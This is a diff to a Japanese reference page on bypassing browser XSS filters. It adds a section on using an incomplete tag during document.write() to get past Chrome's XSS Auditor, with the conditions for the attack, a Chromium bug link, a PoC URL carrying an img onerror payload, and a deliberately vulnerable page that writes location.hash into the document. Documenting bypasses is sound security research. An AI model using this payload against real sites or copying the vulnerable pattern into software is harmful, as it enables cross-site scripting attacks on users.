@@ -35,6 +35,7 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
       - [jQueryの利用](#jqueryの利用)
       - [underscore.jsの利用](#underscorejsの利用)
       - [JSXTransformer/babel-standaloneなどのJSX変換スクリプトの利用](#jsxtransformerbabel-standaloneなどのjsx変換スクリプトの利用)
+    - [document.write()時に半端なタグを利用する(Chromeのみ)](#documentwrite時に半端なタグを利用するchromeのみ)
     - [半端なformタグの利用(情報の取得のみ)(Safariのみ)](#半端なformタグの利用情報の取得のみsafariのみ)
   - [過去のバイパス](#過去のバイパス)
 - [IE/EdgeのXSSフィルター](#ieedgeのxssフィルター)
@@ -462,6 +463,25 @@ PoC:
 ```html
 <link rel=import href=/bypass/babel-standalone.html><svg><script type=text/jsx>//<!--
 alert(1)//--></svg><script>0</script>
+```
+### `document.write()`時に半端なタグを利用する(Chromeのみ)
+攻撃可能条件:
+1. URLを`document.write()`するXSSがある
+2. `document.write()`する後ろに別のHTMLタグがある(以下のPoCの場合、`</body>`がこのタグに該当)
+
+参考URL:
+* https://bugs.chromium.org/p/chromium/issues/detail?id=421786
+
+PoC:
+
+https://vulnerabledoma.in/bypass/dom_docwrite#%3Cimg%20src=x%20onerror=alert(1)//
+```html
+<body>
+<script>
+hash=location.hash.slice(1);
+document.write(decodeURIComponent(hash));
+</script>
+</body>
 ```
 ### 半端なformタグの利用(情報の取得のみ)(Safariのみ)
 攻撃可能条件:
